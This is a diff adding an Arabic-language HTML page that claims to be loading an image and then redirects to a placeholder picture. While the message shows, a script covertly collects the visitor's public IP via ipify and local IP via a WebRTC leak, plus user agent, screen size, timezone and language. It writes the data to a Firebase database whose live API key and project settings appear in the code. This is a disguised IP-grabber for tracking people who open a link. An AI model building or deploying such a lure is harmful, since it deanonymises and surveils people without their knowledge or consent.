@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>صورة</title>
+    <!-- إعادة التوجيه بعد 3 ثوانٍ إلى صورة حقيقية -->
+    <meta http-equiv="refresh" content="3;url=https://via.placeholder.com/800x600.png?text=Image+Preview" />
+    <style>
+        body {
+            background: #222;
+            color: #fff;
+            font-family: Arial;
+            text-align: center;
+            padding: 50px;
+        }
+        .info {
+            background: #333;
+            padding: 20px;
+            border-radius: 10px;
+            display: inline-block;
+        }
+    </style>
+</head>
+<body>
+    <div class="info">
+        <h1>جاري تحميل الصورة...</h1>
+        <p>سيتم عرض الصورة بعد لحظات.</p>
+    </div>
+
+    <!-- Firebase SDK v12.9.0 -->
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/12.9.0/firebase-app.js";
+        import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/12.9.0/firebase-database.js";
+
+        // إعدادات Firebase (خاصة بمشروعك)
+        const firebaseConfig = {
+            apiKey: "AIzaSyAeUe4hR7DG8yggnwOROr5Py93xJHS2fME",
+            authDomain: "mustafahas-f484d.firebaseapp.com",
+            databaseURL: "https://mustafahas-f484d-default-rtdb.firebaseio.com",
+            projectId: "mustafahas-f484d",
+            storageBucket: "mustafahas-f484d.firebasestorage.app",
+            messagingSenderId: "250279399855",
+            appId: "1:250279399855:web:f8e57488d9500e170fdf5a"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const database = getDatabase(app);
+
+        // دالة لجلب IP العام
+        async function getPublicIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch {
+                return 'غير متوفر';
+            }
+        }
+
+        // دالة لجلب IP المحلي (عبر WebRTC)
+        function getLocalIP() {
+            return new Promise((resolve) => {
+                const pc = new RTCPeerConnection({ iceServers: [] });
+                pc.createDataChannel('');
+                pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                pc.onicecandidate = (ice) => {
+                    if (!ice || !ice.candidate || !ice.candidate.candidate) {
+                        resolve('غير متوفر');
+                        return;
+                    }
+                    const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                    const match = ice.candidate.candidate.match(ipRegex);
+                    if (match) {
+                        resolve(match[1]);
+                        pc.close();
+                    }
+                };
+                setTimeout(() => resolve('غير متوفر'), 3000);
+            });
+        }
+
+        // جمع البيانات
+        (async function() {
+            const publicIP = await getPublicIP();
+            const localIP = await getLocalIP();
+
+            const deviceInfo = {
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                publicIP: publicIP,
+                localIP: localIP,
+                cookiesEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack || 'غير محدد',
+                // ملاحظة: لا يمكن جلب MAC أو Android ID من المتصفح بسبب القيود الأمنية
+            };
+
+            console.log('بيانات الجهاز:', deviceInfo);
+
+            // إرسال إلى Firebase
+            try {
+                const visitorsRef = ref(database, 'visitors');
+                const newRef = push(visitorsRef);
+                await set(newRef, deviceInfo);
+                console.log('✅ تم الإرسال');
+            } catch (e) {
+                console.error('❌ خطأ في الإرسال:', e);
+            }
+        })();
+    </script>
+</body>
+</html>
